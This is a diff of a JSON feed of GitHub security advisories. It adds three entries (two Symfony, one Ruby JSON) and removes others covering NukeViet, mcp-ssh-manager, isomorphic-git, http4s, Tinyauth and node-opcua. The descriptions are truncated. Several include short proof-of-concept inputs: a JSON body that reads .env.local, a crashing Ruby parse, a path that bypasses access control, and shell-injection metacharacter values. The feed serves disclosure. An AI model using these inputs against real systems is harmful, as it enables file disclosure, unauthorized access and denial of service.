+      "description": "### Description\n\n`DataUriNormalizer` builds `\\SplFileInfo`, `\\SplFileObject` and `Symfony\\Component\\HttpFoundation\\File\\File` objects from data URIs, for those exact types only. A property typed with a subclass of them, like `UploadedFile`, was left to `ObjectNormalizer`, which instantiated it through its constructor from the denormalized data, path, original name and `test` flag included. With `#[MapRequestPayload]` and a DTO holding an `UploadedFile` property, which is how uploads are mapped in Symfony 8.1, a request needs no upload at all to make the application handle any file of the server as one:\n\n```json\n{\"name\": \"x\", \"image\": {\"path\": \"/path/to/project/.env.local\", \"originalName\": \"a.png\", \"test\": true}}\n```\n\nThe same works with a form body, and with any code that deserializes untrusted data into a type holding such a property, on every maintained branch. `test: true` makes `Uplo",
+      "severity": "high",
+      "published": "2026-12-01T21:17:23+00:00",
+      "link": "https://github.com/advisories/GHSA-h38r-xrmh-cwhr"
+    },
+    {
+      "cve": "CVE-2026-141523",
+      "ghsa": "GHSA-cjpr-jw2g-fw99",
+      "title": "Ruby JSON: Out of Bound Write in parser when `allow_control_characters: true` is enabled",
+      "description": "### Summary\n\nParsing invalid JSON with the `allow_control_characters: true` option enabled can result in an out of bound write, potentially corrupting the heap, but more likely a VM crash.\n\n### Details\n\nIf an ASCI control character is preceded by a backslash, the bound checks can be defeated.\n\nOriginally fixed as a regular bug in `json` `1.9.3`.\n\n### Proof of concept\n\nThe issue can easily be reproduced with a backslash followed by a control character. Some padding is required.\n\n```ruby\nrequire \"json\"\ndoc = '\"' + (\"A\" * 4096) + \"\\\\\\x01\" + '\"'\nJSON.parse(doc, allow_control_characters: true)\n```\n\n### Impact\n\nIf the `allow_control_characters: true` option is used to parse untrusted input, it could be used as a DOS vector.",
+      "severity": "medium",
+      "published": "2026-12-01T21:15:43+00:00",
+      "link": "https://github.com/advisories/GHSA-cjpr-jw2g-fw99"
+    },
+    {
+      "cve": "CVE-2026-118516",
+      "ghsa": "GHSA-xqw3-x93m-887x",
+      "title": "Symfony: Host Placeholders Can Match the Start of the Path in Compiled URL Matchers, Bypassing Path-Based Access Control",
+      "description": "### Description\n\nFor routes that have a host, `CompiledUrlMatcher` matches the string `$host.'.'.$pathinfo` against the host regexp followed by the path regexp. A host placeholder could match `/`, so it could eat the start of the path, while `UrlMatcher` matches the host and the path separately and finds no route. Rules that look at the path, such as `access_control` entries and the `pattern` of firewalls, judge the real path, so they do not apply, while the controller of the route runs.\n\nWith the route `/admin/report/{id}`, the host `app.{domain}` and `access_control: [{ path: ^/admin, roles: ROLE_ADMIN }]`, an anonymous request for `/admin/report/1` is sent to the login page, while one with the host `app` and the path `/x./admin/report/1` reaches the controller, with `domain=\"/x\"`. With the requirement `domain: .+`, the real host name works: `app.example.com` and `/x./admin/report/1` m",
+      "severity": "medium",
+      "published": "2026-12-01T21:13:26+00:00",
+      "link": "https://github.com/advisories/GHSA-xqw3-x93m-887x"
+    },
     {
       "cve": "CVE-2026-140252",
       "ghsa": "GHSA-25mm-r35j-6hgm",
@@ -627,114 +906,6 @@
       "severity": "high",
       "published": "2026-11-30T20:30:45+00:00",
       "link": "https://github.com/advisories/GHSA-8xch-674f-grqr"
-    },
-    {
-      "cve": "CVE-2026-94563",
-      "ghsa": "GHSA-j79f-jrwm-2f2h",
-      "title": "NukeViet CMS: Authenticated path traversal to arbitrary file write via S/MIME certificate CN in SMTP settings",
-      "description": "## Summary\nWhen an authenticated non-super administrator (settings-module admin) adds an S/MIME signing certificate via the `smimeadd` handler (`admin/settings/smtp.php:220-296`), the on-disk output filename is derived **entirely from the certificate's X.509 Subject CN** with only `str_replace('@','__')` applied. Because an X.509 CN may legally contain `/` and `..`, an attacker who crafts a self-signed cert with a traversal CN writes attacker-controlled PEM data to an attacker-chosen path (constrained to `.key`/`.crt`/`.pem` extensions, within already-existing writable directories).\n\nThis is a distinct, unpatched sink — the write-side analogue of a previously fixed delete-side path-traversal class — in a file the prior fix never touched.\n\n## Root Cause\n`admin/settings/smtp.php` `smimeadd` handler:\n- `openssl_pkcs12_read` + `openssl_x509_parse` extract the Subject CN (:268).\n- The ONLY tr",
-      "severity": "medium",
-      "published": "2026-11-30T20:29:56+00:00",
-      "link": "https://github.com/advisories/GHSA-j79f-jrwm-2f2h"
-    },
-    {
-      "cve": "CVE-2026-129995",
-      "ghsa": "GHSA-qwwm-vrm9-4mw8",
-      "title": "mcp-ssh-manager: Remote code execution (RCE) via command injection in the backup subsystem",
-      "description": "## Summary\n\n`src/backup-manager.js` builds shell command strings for the `ssh_backup_*` tools by concatenating **caller-controlled tool arguments** (`database`, `dbUser`, `dbPassword`, `dbHost`, `backupDir`, `paths`, `exclude`, …) directly into the string with **no shell escaping**. The resulting string is passed to `ssh.execCommand()`, which runs it through the remote server's login shell. An argument that contains shell metacharacters (`;`, `$(...)`, backticks, `|`) therefore executes arbitrary commands on the target server. **This is a remote code execution (RCE) vulnerability**: an attacker who controls the tool arguments gains arbitrary command execution on every remote server the MCP instance manages, running as the configured SSH user.\n\nThis is the **same vulnerability class** that was fixed for the database helpers in **CVE-2026-77383 / GHSA-4jx9-2fwj-pg4j**. That fix added a cen",
-      "severity": "high",
-      "published": "2026-11-30T20:02:31+00:00",
-      "link": "https://github.com/advisories/GHSA-qwwm-vrm9-4mw8"
-    },
-    {
-      "cve": "CVE-2026-86017",
-      "ghsa": "GHSA-pvh8-4vwp-j58p",
-      "title": "isomorphic-git: Arbitrary File Write via Symlink",
-      "description": "### Summary\nThere is an **arbitrary file write vulnerability** in `isomorphic-git` (verified on `v1.38.7`). When applying tree changes during `git cherry-pick`, the helper `applyTreeChanges` materializes files by joining the worktree root with the entry path and writing the blob contents, but it never checks whether any leading path component is a symbolic link. An attacker who can cause a victim repository to contain a tracked symlink such as `link -> /` can later supply a cherry-pick tree containing `link/tmp/<file>`; `isomorphic-git` follows the symlink and writes the file outside the worktree. This vulnerability may lead to remote code execution, privilege escalation, data corruption, or denial of service.\n\n### Details\nThe vulnerable logic is in `applyTreeChanges` at `src/utils/walkerToTreeEntryMap.js:260-295`. For every changed blob it builds the on-disk path and writes it directly:",
-      "severity": "high",
-      "published": "2026-11-30T20:00:55+00:00",
-      "link": "https://github.com/advisories/GHSA-pvh8-4vwp-j58p"
-    },
-    {
-      "cve": "CVE-2026-61832",
-      "ghsa": "GHSA-9xfw-vx6g-wpmm",
-      "title": "NukeViet CMS: PHP Object Injection to RCE in extension store via unverified HTTP response",
-      "description": "### Impact\n\n**PHP Object Injection leading to Remote Code Execution (RCE).**\n\nThe extension/store management handlers deserialize an HTTP response body with an unrestricted `unserialize()` (no `allowed_classes` restriction), while the bundled HTTP client disables TLS certificate verification by default. Because the certificate of the remote endpoint is not validated, a network / man-in-the-middle (MITM) attacker positioned on the path to the store endpoint (e.g. via DNS spoofing, a hostile/shared network, or a compromised resolver/upstream) can substitute the response body with an attacker-chosen PHP serialized payload.\n\nOn deserialization, the payload instantiates an in-tree POP gadget (`GuzzleHttp\\Cookie\\FileCookieJar`), whose destructor writes attacker-controlled content to an attacker-chosen path. This allows writing a `.php` file under the web root and achieving arbitrary code execu",
-      "severity": "high",
-      "published": "2026-11-30T19:55:15+00:00",
-      "link": "https://github.com/advisories/GHSA-9xfw-vx6g-wpmm"
-    },
-    {
-      "cve": "CVE-2026-77383",
-      "ghsa": "GHSA-4jx9-2fwj-pg4j",
-      "title": "mcp-ssh-manager: Command injection in database helpers (ssh_db_list / ssh_db_dump / ssh_db_import)",
-      "description": "### Impact\n\nEvery `ssh_db_*` tool argument — `database`, `table`, `collection`, output/input file paths, and the `user` / `host` / `port` / `password` connection fields — arrives from tool-call parameters and was interpolated directly into a **shell-evaluated** command string in `src/database-manager.js`. A caller able to invoke a database tool with a crafted value (`$(...)`, backticks, `; cmd`, `| cmd`, `&& cmd`, bare `> file`) achieves **arbitrary command execution on the configured SSH target**, under the account the MCP server uses.\n\nThe strongest path is **`ssh_db_list`**: it is documented and classified as read-only, so it remained **allowed in the `readonly` and `restricted`** per-server security modes while still reaching an injectable builder — bypassing the boundary those modes are meant to enforce. `ssh_db_dump` / `ssh_db_import` are blocked in `readonly` but remain injectable",
-      "severity": "high",
-      "published": "2026-11-30T19:52:11+00:00",
-      "link": "https://github.com/advisories/GHSA-4jx9-2fwj-pg4j"
-    },
-    {
-      "cve": "CVE-2026-77355",
-      "ghsa": "GHSA-6fxm-h49m-4fg3",
-      "title": "isomorphic-git: NTFS .git::$INDEX_ALLOCATION alias bypass writes into the active gitdir",
-      "description": "## Summary\n\n`isomorphic-git@1.38.6` incompletely implements Git's reserved `.git` pathname validation. Its tree parser rejects literal and normalized `.git` names and selected NTFS 8.3 aliases, but it does not reject a colon after `.git`.\n\nOn Windows NTFS, the directory name:\n\n```text\n.git::$INDEX_ALLOCATION\n```\n\naliases the real `.git` directory. A repository containing that tree entry can therefore cause `clone()` or checkout to write attacker-controlled files into trusted repository metadata. In the demonstrated proof, the clone replaces the real `.git/config` and writes a batch file under the real `.git/hooks` directory. A subsequent ordinary native `git status` reads the poisoned `core.fsmonitor` value and executes the marker-only batch file.\n\nThe guaranteed vulnerability is the gitdir write during isomorphic-git checkout. The command-execution step is a follow-on action by native G",
-      "severity": "high",
-      "published": "2026-11-30T19:22:58+00:00",
-      "link": "https://github.com/advisories/GHSA-6fxm-h49m-4fg3"
-    },
-    {
-      "cve": "CVE-2026-69217",
-      "ghsa": "GHSA-p83c-4wj9-p6w9",
-      "title": "http4s: Ember Server Accepts Duplicate Content-Length Headers",
-      "description": "Ember's HTTP/1.1 parser accepts a request that carries two `Content-Length` headers with differing values, accepting the latter value.  [RFC 9112 §6.3](https://www.rfc-editor.org/info/rfc9112/#section-6.3-2.5) requires a recipient to respond `400` (Bad Request) and close the connection. \n\nWhen an Ember server is deployed behind a intermediary that frames on a different occurrence of the header, HTTP request smuggling (CL.CL desync) is possible.\n\n## Impact\n\n### Server\n\nThe server is vulnerable to HTTP request smuggling when deployed as an origin behind an intermediary that maintains keep-alive connections and frames requests using a different Content-Length value than Ember, which uses a last-wins policy.\n\n- Front-end security bypass: the smuggled request reaches paths the intermediary might have blocked, with attacker-chosen method and headers.\n- Cross-user request hijack: a dangling smu",
-      "severity": "high",
-      "published": "2026-11-30T18:41:03+00:00",
-      "link": "https://github.com/advisories/GHSA-p83c-4wj9-p6w9"
-    },
-    {
-      "cve": "CVE-2026-69212",
-      "ghsa": "GHSA-2rgg-r783-mrx4",
-      "title": "http4s: FollowRedirect exposes sensitive headers on same-authority HTTPS-to-HTTP redirects",
-      "description": "The `FollowRedirect` client middleware strips sensitive headers (e.g., `Authorization`, `Cookie`)\nheaders only when the redirect target has a different authority.  Because authority excludes the scheme, a redirect from `https://example.com` to `http://example.com` (same authority) is treated as same-origin, and the sensitive headers are propagated over the plaintext hop where a network observer can capture them.\n\n## Impact\n\nDisclosure of `Authorization` / `Cookie` credentials in cleartext to a network observer when a server issues (or is induced to issue) an https->http same-authority redirect.\n\nThe CVSS base (5.9) reflects a confidentiality-only impact.  The practical severity is low, because exploitation requires both a same-authority scheme downgrade in a redirect and an on-path observer.\n\n## Preconditions\n\n- Application uses the `FollowRedirect` client middleware.\n- The contacted ser",
-      "severity": "medium",
-      "published": "2026-11-30T18:30:53+00:00",
-      "link": "https://github.com/advisories/GHSA-2rgg-r783-mrx4"
-    },
-    {
-      "cve": "CVE-2026-69211",
-      "ghsa": "GHSA-7qh7-rghh-698h",
-      "title": "http4s: Set-Cookie rendering does not escape attribute delimiters",
-      "description": "## Summary\n\n`ResponseCookie.render` writes the cookie `name`, `content`, `domain`, `path`, and `extension` fields verbatim, with no sanitization of `;` or control characters.  An application that places attacker-controlled data into any of these fields lets the attacker inject additional cookie attributes (`Domain=`, `Path=`, `SameSite=None`, etc.) by embedding `; `, widening a cookie's scope or downgrading its protections.\n\n## Impact\n\nCookie attribute injection: scope widening (`Domain`), `SameSite` downgrade, or overriding security-relevant attributes for applications that render attacker-influenced data in a `ResponseCookie` field. CR/LF in a field also threatens header splitting on backends that do not strip them.\n\n## Preconditions\n\n- Application constructs a `ResponseCookie` with attacker-influenced `content`, `name`, `path`, `domain`, or `extension`.\n- The application does not inde",
-      "severity": "medium",
-      "published": "2026-11-30T18:09:38+00:00",
-      "link": "https://github.com/advisories/GHSA-7qh7-rghh-698h"
-    },
-    {
-      "cve": "CVE-2026-69210",
-      "ghsa": "GHSA-3j86-pj9g-jchr",
-      "title": "http4s WebSocket decoder accepts negative length, causing infinite decode loop",
-      "description": "WebSocket's `FrameTranscoder.bodyLength` reads a 64-bit extended payload length and rejects only values greater than `Integer.MAX_VALUE`. A negative length passes validation. This makes the decoder return an empty frame without advancing the buffer, and drives the decode loop into an uninterruptible infinite loop.  This pins a CPU and grows an `ArrayBuffer` unbounded.\n\nThe defective transcoder is in `http4s-core`, but the denial of service manifests with `http4s-ember-server`.\n\n## Impact\n\nA single frame can pin one worker at 100% CPU in an uninterruptible loop and grows memory unboundedly, resulting in a denial of service.\n\n## Preconditions\n\n- Server exposes a WebSocket endpoint via an Ember server.\n- Attacker completes the WebSocket handshake.\n\n## Workarounds\n\nNone\n\n## Resources\n\n- [RFC 6455 §5.2](https://www.rfc-editor.org/info/rfc6455/#section-5.2): Base Framing Protocol",
-      "severity": "high",
-      "published": "2026-11-30T18:08:11+00:00",
-      "link": "https://github.com/advisories/GHSA-3j86-pj9g-jchr"
-    },
-    {
-      "cve": "CVE-2026-137182",
-      "ghsa": "GHSA-vx8c-f5hh-c8pf",
-      "title": "Tinyauth: Nginx authentication bypass via spoofed X-Original-URL header",
-      "description": "**Summary**\n\nTinyauth's Nginx forward-auth endpoint trusts the client-supplied `X-Original-URL` header when determining which application's access controls to enforce. This allows an attacker to bypass authentication by referencing another application's public path or bypass application-specific access restrictions by referencing an application they are authorized to access.\n\n**Who is impacted**\n\nInstances using Tinyauth's `/api/auth/nginx` endpoint with Nginx or Nginx Proxy Manager configurations that do not explicitly overwrite or remove the `X-Original-URL` header. Both unauthenticated users and authenticated users with restricted application access may exploit this vulnerability.\n\n**Temporary mitigation**\n\nAdministrators should configure Nginx to remove the client-supplied `X-Original-URL` header before forwarding authorization requests to Tinyauth.\n\nAdd the following directive insid",
-      "severity": "critical",
-      "published": "2026-11-30T18:03:20+00:00",
-      "link": "https://github.com/advisories/GHSA-vx8c-f5hh-c8pf"
-    },
-    {
-      "cve": "CVE-2026-69200",
-      "ghsa": "GHSA-cv5q-7543-48q4",
-      "title": "node-opcua-client is vulnerable to prototype pollution via fieldsToJson()",
-      "description": "### Summary\n\nA Prototype Pollution vulnerability exists in `node-opcua-client@2.144.0` due to an unsafe internal implementation of the `fieldsToJson()` function, which allows attackers to inject malicious properties into the global prototype chain via unsanitized field names.\n\nAlthough [CVE-2024-57086](https://nvd.nist.gov/vuln/detail/CVE-2024-57086) addressed this issue in the `node-opcua-alarm-condition` package, this is a **distinct vulnerability** in `node-opcua-client` which implements its own `fieldsToJson()` logic.\n\n---\n\n### Details\n\nIn `node-opcua-client@2.144.0`, the internal file `client_alarm.ts` contains a method `fieldsToJson()` that performs direct assignments like:\n\n```ts\noutput[field] = value;\n```\n\n### PoC\n```javascript\nimport { fieldsToJson } from 'node-opcua-client/dist/alarms_and_conditions/client_alarm.js';\n\nconsole.log(\"Before:\", JSON.stringify({}.__proto__));\n\nfield",
-      "severity": "low",
-      "published": "2026-11-30T17:33:43+00:00",
-      "link": "https://github.com/advisories/GHSA-cv5q-7543-48q4"
     }
   ]
 }
